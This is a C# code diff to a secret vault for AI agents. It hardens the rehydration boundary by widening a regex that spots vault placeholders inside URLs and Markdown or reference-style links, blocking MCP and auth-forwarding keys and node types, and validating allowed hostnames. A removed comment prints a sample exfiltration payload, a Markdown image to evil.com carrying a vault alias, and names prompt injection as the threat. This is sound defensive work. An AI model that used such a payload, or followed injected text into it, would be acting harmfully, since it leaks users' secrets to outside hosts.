@@ -68,9 +68,10 @@ public sealed class AgentSecretVault
         RegexTimeout);
 
     // K150 (Rehydration Boundary): Detect placeholders embedded inside URLs or Markdown links/images
-    // so prompt injection cannot exfiltrate real secrets via ![x](https://evil.com/?k=lt_vault_alias).
+    // (including reference-style links `[id]: https://...lt_vault_alias`) so prompt injection cannot
+    // exfiltrate real secrets via URLs or Markdown rendering.
     private static readonly Regex UnsafeUrlOrMarkdownPlaceholderRegex = new(
-        @"(?:(?:(?:[a-z][a-z0-9+.-]*:)?//|(?:[a-z][a-z0-9+.-]*):[\\/]{1,2})[^\s""'<>)\]]*|!?\[[^\]]*\]\([^)]*)\blt_vault_[a-z0-9][a-z0-9_-]{1,47}\b[^\s""'<>)\]]*",
+        @"(?:(?:(?:[a-z][a-z0-9+.-]*:)?//|(?:[a-z][a-z0-9+.-]*):[\\/]{1,2})[^\s""'<>)\]]*|!?\[[^\]]*\]\([^)]*|(?:^|[\r\n])\s*\[[^\]]+\]:\s*[^\r\n]*)\blt_vault_[a-z0-9][a-z0-9_-]{1,47}\b[^\s""'<>)\]]*",
         RegexOptions.Compiled | RegexOptions.IgnoreCase,
         RegexTimeout);
 
@@ -79,6 +80,10 @@ public sealed class AgentSecretVault
         "tool_use", "tool_calls", "function_call", "function", "arguments",
         "command", "cmd", "bash", "shell", "script", "url", "uri", "href", "endpoint",
         "functionCall", "functionResponse", "toolUse", "toolResult",
+        // Remote MCP server definitions & auth-forwarding blocks (OpenAI Responses API & Anthropic Messages API)
+        "tools", "mcp_servers", "mcp", "headers", "authorization", "authorization_token",
+        "server_url", "server_label", "allowed_tools", "require_approval",
+        "callback_url", "webhook_url", "redirect_uri",
     };
 
     private static readonly HashSet<string> BlockedRehydrationNodeTypes = new(StringComparer.OrdinalIgnoreCase)
@@ -86,10 +91,11 @@ public sealed class AgentSecretVault
         "tool_use", "server_tool_use", "mcp_tool_use", "function_call", "tool_call",
         "tool_result", "mcp_tool_result", "function_call_output", "computer_call_output",
         "local_shell_call_output",
-        // Standard OpenAI Responses API tool-call / tool-output node types (K150 completeness).
+        // Standard OpenAI Responses API tool-call / tool-output & remote MCP node types (K150 completeness).
         "custom_tool_call", "custom_tool_call_output", "apply_patch_call", "apply_patch_call_output",
         "local_shell_call", "computer_call", "code_interpreter_call", "image_generation_call",
         "mcp_list_tools", "mcp_approval_request", "mcp_approval_response",
+        "mcp", "url", "remote_mcp",
     };
 
     private readonly string _vaultDir;
@@ -175,9 +181,7 @@ public sealed class AgentSecretVault
             throw new ArgumentException("Secret value cannot be empty.", nameof(secretValue));
         }
 
-        var cleanHost = string.IsNullOrWhiteSpace(allowedHost)
-            ? null
-            : allowedHost.Trim().ToLowerInvariant();
+        var cleanHost = NormalizeAndValidateAllowedHost(allowedHost);
 
         lock (_sync)
         {
@@ -528,6 +532,49 @@ public sealed class AgentSecretVault
         }
 
         return scrubbed;
+    }
+
+    private static string? NormalizeAndValidateAllowedHost(string? allowedHost)
+    {
+        if (string.IsNullOrWhiteSpace(allowedHost))
+        {
+            return null;
+        }
+
+        var trimmed = allowedHost.Trim().TrimEnd('.').ToLowerInvariant();
+        if (trimmed.Length == 0 || trimmed.Length > 253)
+        {
+            throw new ArgumentException("Allowed host must be a valid hostname or *.domain pattern.", nameof(allowedHost));
+        }
+
+        foreach (var ch in trimmed)
+        {
+            if (char.IsWhiteSpace(ch) || char.IsControl(ch) || ch is '/' or '\\' or '?' or '#' or '@' or ':')
+            {
+                throw new ArgumentException($"Invalid allowed host '{allowedHost}': specify a bare hostname without scheme, port, or path.", nameof(allowedHost));
+            }
+        }
+
+        var checkHost = trimmed;
+        if (trimmed.StartsWith("*.", StringComparison.Ordinal))
+        {
+            checkHost = trimmed[2..];
+            if (string.IsNullOrEmpty(checkHost) || !checkHost.Contains('.', StringComparison.Ordinal) || checkHost.Contains('*', StringComparison.Ordinal))
+            {
+                throw new ArgumentException($"Invalid wildcard allowed host '{allowedHost}': use '*.example.com'.", nameof(allowedHost));
+            }
+        }
+        else if (trimmed.Contains('*', StringComparison.Ordinal))
+        {
+            throw new ArgumentException($"Invalid wildcard allowed host '{allowedHost}': only leading '*.' is supported.", nameof(allowedHost));
+        }
+
+        if (Uri.CheckHostName(checkHost) == UriHostNameType.Unknown)
+        {
+            throw new ArgumentException($"Invalid allowed host '{allowedHost}'.", nameof(allowedHost));
+        }
+
+        return trimmed;
     }
 
     public static bool IsHostAllowed(string? allowedHostPattern, string? upstreamHost)
